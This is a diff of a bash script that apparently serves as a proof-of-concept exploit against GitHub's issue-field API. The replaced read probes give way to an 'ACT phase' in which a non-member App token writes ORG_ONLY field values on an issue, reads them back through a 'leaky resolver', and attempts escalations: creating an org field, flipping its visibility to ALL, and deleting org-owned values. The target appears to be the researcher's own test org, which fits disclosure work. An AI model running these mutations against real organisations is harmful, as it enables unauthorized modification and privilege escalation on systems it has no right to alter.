@@ -1,35 +1,40 @@
 #!/bin/bash
-# Run 2: does the non-member App actor read the ORG_ONLY VALUE, not just its count?
+# ACT phase: non-member GitHub App installation token (github-actions[bot]) writes
+# ORG_ONLY issue-field values on tooforg/public-test-repo#167, a repo it is NOT
+# installed on and whose org it is not a member of.
 API="https://api.github.com"; AUTH="Authorization: Bearer ${GH_TOKEN}"
-VFRAG='fragment V on IssueFieldValue { __typename ... on IssueFieldSingleSelectValue { id name value optionId color description field { __typename ... on IssueFieldSingleSelect { id name visibility } } } ... on IssueFieldDateValue { id value field { __typename ... on IssueFieldDate { id name visibility } } } }'
-gq () { echo "===== GQL $1 ====="; jq -nc --arg q "$2" '{query:$q}' > /tmp/q.json
+gq () { echo "===== GQL $1 ====="; echo "-- request:"; cat /tmp/q.json; echo; echo "-- response:";
   curl -sS -w "\nHTTP_STATUS:%{http_code}\n" -X POST "$API/graphql" -H "$AUTH" -H "Content-Type: application/json" -d @/tmp/q.json
   echo "===== END GQL $1 ====="; }
-rq () { echo "===== REST $1 ====="; echo "-- $2 $3"
-  curl -sS -D - -w "\nHTTP_STATUS:%{http_code}\n" -X "$2" "$API$3" -H "$AUTH" -H "Accept: application/vnd.github+json" -H "X-GitHub-Api-Version: 2022-11-28" ${4:+-H "Content-Type: application/json" -d @"$4"}
-  echo "===== END REST $1 ====="; }
+mk () { jq -nc --arg q "$1" '{query:$q}' > /tmp/q.json; }
 
-echo "############ P1  THE PRIMITIVE: full value read on issue #1 ############"
-gq P1 "{repository(owner:\"tooforg\",name:\"public-test-repo\"){nameWithOwner isPrivate issue(number:1){number state viewerCanSetFields issueFieldValues(first:20){totalCount nodes{...V}}}}} $VFRAG"
+echo "############ A0  actor identity + proof of NO grant on tooforg ############"
+mk '{viewer{login __typename}}'; gq A0
+echo "-- REST org endpoint as this same token (expect 403 integration):"
+curl -sS -w "\nHTTP_STATUS:%{http_code}\n" "$API/orgs/tooforg/issue-fields" -H "$AUTH" -H "Accept: application/vnd.github+json"
+echo "-- REST write twin on the SAME row (expect 403 integration):"
+echo '[{"field_id":40471270,"value":"High"}]' > /tmp/w.json
+curl -sS -w "\nHTTP_STATUS:%{http_code}\n" -X PUT "$API/repos/tooforg/public-test-repo/issues/167/issue-field-values" -H "$AUTH" -H "Accept: application/vnd.github+json" -H "Content-Type: application/json" -d @/tmp/w.json
 
-echo "############ P2  SAME ROW VIA REST (control) ############"
-rq P2 GET /repos/tooforg/public-test-repo/issues/1/issue-field-values ""
-rq P2b GET "/repos/tooforg/public-test-repo/issues/1" ""
+echo "############ A1  THE ACT: GraphQL setIssueFieldValue as the non-member ############"
+mk 'mutation{setIssueFieldValue(input:{issueId:"I_kwDORspX2c8AAAABLRgHCQ",issueFields:[{fieldId:"IFSS_kgDOAmmK5g",singleSelectOptionId:"IFSSO_kgDOBDibLQ"},{fieldId:"IFSS_kgDOAmmK6Q",singleSelectOptionId:"IFSSO_kgDOBDibMA"},{fieldId:"IFD_kgDOAmmK5w",dateValue:"2085-11-26"},{fieldId:"IFD_kgDOAmmK6A",dateValue:"2019-11-15"}]}){clientMutationId}}'
+gq A1
 
-echo "############ P3  ISSUE NODE-ID PATH (two paths, one object) ############"
-gq P3 "{node(id:\"I_kwDORspX2c71CUse\"){__typename ... on Issue{number issueFieldValues(first:20){totalCount nodes{...V}}}}} $VFRAG"
+echo "############ A2  attacker-side readback through the leaky resolver ############"
+mk '{repository(owner:"tooforg",name:"public-test-repo"){issue(number:167){number title issueFieldValues(first:20){totalCount nodes{__typename ... on IssueFieldSingleSelectValue{id name value field{__typename ... on IssueFieldSingleSelect{name visibility}}} ... on IssueFieldDateValue{id value field{__typename ... on IssueFieldDate{name visibility}}}}}}}}'
+gq A2
 
-echo "############ P4  BULK CONNECTION WALK (cardinality axis) ############"
-gq P4 "{repository(owner:\"tooforg\",name:\"public-test-repo\"){issues(first:100,states:[OPEN,CLOSED],orderBy:{field:CREATED_AT,direction:ASC}){totalCount nodes{number state issueFieldValues(first:10){totalCount nodes{...V}}}}}} $VFRAG"
+echo "############ A3  escalation: can the non-member DEFINE an org field? ############"
+mk 'mutation{createIssueField(input:{ownerId:"O_kgDOEBWenw",name:"NONMEMBER-PROBE-DELETEME",dataType:SINGLE_SELECT,visibility:ALL,singleSelectOptions:[{name:"x",color:GRAY}]}){issueField{__typename ... on IssueFieldSingleSelect{id name visibility}}}}'
+gq A3
 
-echo "############ P5  SEARCH AS READER ############"
-gq P5 "{search(query:\"repo:tooforg/public-test-repo is:issue\",type:ISSUE,first:50){issueCount nodes{__typename ... on Issue{number state issueFieldValues(first:10){totalCount nodes{...V}}}}}} $VFRAG"
+echo "############ A4  escalation: flip ORG_ONLY -> ALL on an existing definition ############"
+mk 'mutation{updateIssueField(input:{issueFieldId:"IFSS_kgDOAmmK5g",visibility:ALL}){issueField{__typename ... on IssueFieldSingleSelect{id name visibility}}}}'
+gq A4
 
-echo "############ P6  OTHER TOOFORG REPOS ############"
-gq P6 "{a:repository(owner:\"tooforg\",name:\"private-test-repo\"){nameWithOwner isPrivate issues(first:30){nodes{number issueFieldValues(first:10){totalCount nodes{...V}}}}} b:repository(owner:\"tooforg\",name:\"sub-issue-test\"){nameWithOwner issues(first:30){nodes{number issueFieldValues(first:10){totalCount nodes{...V}}}}} c:repository(owner:\"tooforg\",name:\"stolen-fork-test\"){nameWithOwner issues(first:30){nodes{number issueFieldValues(first:10){totalCount nodes{...V}}}}}} $VFRAG"
-
-echo "############ P7  WRITE with the CORRECT input shape (viewerCanSetFields said true) ############"
-gq P7 'mutation{setIssueFieldValue(input:{issueId:"I_kwDORspX2c71CUse",issueFields:[{fieldId:"IFSS_kgDOAmmK5g",singleSelectOptionId:"IFSSO_kgDOBDibLQ"}]}){clientMutationId}}'
-gq P7r "{repository(owner:\"tooforg\",name:\"public-test-repo\"){issue(number:1){issueFieldValues(first:20){totalCount nodes{...V}}}}} $VFRAG"
-gq P8 'mutation{setIssueFieldValue(input:{issueId:"I_kwDORspX2c71CUse",issueFields:[{fieldId:"IFSS_kgDOAmmK5g",singleSelectOptionId:"IFSSO_kgDOBDibLQ",suggest:true,confidence:HIGH,rationale:"bot actor suggest branch"}]}){clientMutationId}}'
+echo "############ A5  escalation: DELETE a value the org owns (issue #166) ############"
+mk 'mutation{setIssueFieldValue(input:{issueId:"I_kwDORspX2c8AAAABLRX_mA",issueFields:[{fieldId:"IFSS_kgDOAmmK5g",delete:true}]}){clientMutationId}}'
+gq A5
+mk '{repository(owner:"tooforg",name:"public-test-repo"){issue(number:166){issueFieldValues(first:20){totalCount nodes{__typename}}}}}'
+gq A5r
 echo "ALL PROBES DONE"
